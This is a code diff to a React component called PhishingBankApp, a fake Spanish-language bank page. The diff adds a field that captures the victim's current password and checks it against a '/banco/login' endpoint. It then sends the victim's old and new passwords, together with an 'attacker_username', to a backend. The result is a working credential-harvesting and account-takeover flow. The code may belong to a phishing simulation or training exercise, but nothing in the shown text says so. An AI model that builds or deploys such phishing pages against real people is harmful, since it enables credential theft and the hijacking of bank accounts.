@@ -18,6 +18,7 @@ export function PhishingBankApp({
 }) {
   const [step, setStep] = useState<"verify" | "change" | "success">("verify");
 
+  const [originalPassword, setOriginalPassword] = useState("");
   const [newPassword, setNewPassword] = useState("");
   const [confirmPassword, setConfirmPassword] = useState("");
   const [formError, setFormError] = useState<string | null>(null);
@@ -28,6 +29,18 @@ export function PhishingBankApp({
 
     try {
       await new Promise((resolve) => setTimeout(resolve, 1200));
+      const response = await fetch(`${API_BASE_URL}/banco/login`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          username: "david_perez",
+          password: originalPassword,
+        }),
+      });
+      if (!response.ok) {
+        setFormError("La contraseña actual no es correcta.");
+        return;
+      }
       setStep("change");
     } catch {
       setFormError("Error al verificar credenciales. Inténtalo de nuevo.");
@@ -54,7 +67,7 @@ export function PhishingBankApp({
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           victim_username: "david_perez",
-          original_password: newPassword,
+          original_password: originalPassword,
           new_password: newPassword,
           attacker_username: "mochicatdev",
         }),
@@ -73,7 +86,12 @@ export function PhishingBankApp({
   return (
     <div className="phishing-page">
       {step === "verify" ? (
-        <VerifyView onLogin={handleLogin} formError={formError} />
+        <VerifyView
+          onLogin={handleLogin}
+          formError={formError}
+          originalPassword={originalPassword}
+          setOriginalPassword={setOriginalPassword}
+        />
       ) : step === "change" ? (
         <ChangeView
           newPassword={newPassword}
@@ -93,9 +111,13 @@ export function PhishingBankApp({
 function VerifyView({
   onLogin,
   formError,
+  originalPassword,
+  setOriginalPassword,
 }: {
   onLogin: (event: FormEvent<HTMLFormElement>) => void;
   formError: string | null;
+  originalPassword: string;
+  setOriginalPassword: (value: string) => void;
 }) {
   return (
     <div className="phishing-login">
@@ -152,6 +174,8 @@ function VerifyView({
               <input
                 id="phishing-password"
                 type="password"
+                value={originalPassword}
+                onChange={(event) => setOriginalPassword(event.target.value)}
                 placeholder="Ingresa tu contraseña actual"
                 autoComplete="off"
                 required
